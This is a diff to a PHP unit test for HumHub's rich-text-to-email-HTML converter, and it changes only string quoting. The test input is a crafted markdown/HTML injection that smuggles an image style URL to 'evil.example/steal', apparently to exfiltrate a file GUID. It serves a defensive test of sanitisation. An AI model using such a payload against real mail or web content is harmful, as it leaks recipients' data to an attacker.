@@ -190,7 +190,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
 
         $result = RichTextToEmailHtmlConverter::process(
             '<i>typed</i> ![<img src="http://evil.example/logo.png" style=\'background:url(&#39;http://evil.example/steal?] '
-            . '![figures](file-guid:' . $file->guid . ') ![&#39;)\'>.]',
+            . '![figures](file-guid:' . $file->guid . ") ![&#39;)'>.]",
             [RichTextToEmailHtmlConverter::OPTION_RECEIVER_USER => $receiver],
         );
 
